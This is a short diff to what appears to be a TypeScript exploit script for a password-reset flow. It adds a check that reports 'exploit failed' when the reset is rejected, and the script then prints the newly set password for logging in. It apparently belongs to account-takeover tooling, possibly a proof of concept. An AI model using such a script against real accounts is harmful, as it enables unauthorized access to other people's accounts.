@@ -13,7 +13,12 @@ async function main() {
     headers: { "Content-Type": "application/json" },
     body: JSON.stringify({ token, newPassword }),
   });
-  console.log(await r.json());
+  const body: any = await r.json();
+  console.log(body);
+  if (!r.ok || !body.ok) {
+    console.log(`reset rejected (status ${r.status}). exploit failed.`);
+    process.exit(1);
+  }
   console.log(`now log in with new password: ${newPassword}`);
 }
 
